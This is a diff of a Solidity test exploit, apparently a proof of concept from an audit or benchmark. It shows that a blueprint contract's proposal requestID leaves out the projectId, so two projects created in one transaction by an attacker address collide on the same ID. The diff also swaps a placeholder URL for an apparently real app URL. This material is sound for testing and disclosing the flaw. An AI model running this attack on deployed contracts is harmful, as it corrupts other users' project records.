@@ -6,27 +6,27 @@ import "./ExhibitHarness.sol";
 contract Exploit_185_L00_r2 is ExhibitHarness {
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("cond_specific_timing", 1);
 
-        address attacker = address(0xBEEF);
-        bytes32 pidA = keccak256("projectA");
-        bytes32 pidB = keccak256("projectB");
-        string memory rec = "eyJ0eXBlIjoiREEifQ==";
-        string memory url = "https://example.com";
+        address attacker = address(0xA77AC4);
+        string memory param = "eyJ0eXBlIjoiREEifQ==";
+        string memory url = "https://app.crestal.network";
+        bytes32 p1 = keccak256("project-one");
+        bytes32 p2 = keccak256("project-two");
 
-        // Two distinct projects, same user, same block, same base64RecParam.
-        // requestID = keccak(timestamp, user, base64RecParam, chainid) omits projectId/serverURL.
+        // Attacker submits two proposal requests for two distinct projects in the
+        // SAME transaction (hence identical block.timestamp).
         vm.startPrank(attacker);
-        bytes32 reqA = blueprint.createProjectIDAndProposalRequest(pidA, rec, url);
-        bytes32 reqB = blueprint.createProjectIDAndProposalRequest(pidB, rec, url);
+        bytes32 rid1 = blueprint.createProjectIDAndProposalRequest(p1, param, url);
+        bytes32 rid2 = blueprint.createProjectIDAndProposalRequest(p2, param, url);
         vm.stopPrank();
 
-        assertEq(reqA, reqB, "requestIDs did not collide");
-        assertEq(blueprint.getLatestProposalRequestID(attacker), reqB, "latest request not overwritten");
+        // requestID omits projectId -> both projects collide on the same requestID
+        assertEq(rid1, rid2, "proposal requestIDs did not collide");
 
-        (, bytes32 storedA,) = blueprint.getProjectInfo(pidA);
-        (, bytes32 storedB,) = blueprint.getProjectInfo(pidB);
-        assertEq(storedA, storedB, "projects do not share the colliding requestID");
+        (, bytes32 stored1,) = blueprint.getProjectInfo(p1);
+        (, bytes32 stored2,) = blueprint.getProjectInfo(p2);
+        assertEq(stored1, rid1, "p1 requestProposalID mismatch");
+        assertEq(stored2, rid2, "p2 requestProposalID mismatch");
+        assertEq(stored1, stored2, "projects do not share colliding requestID");
     }
 }
-
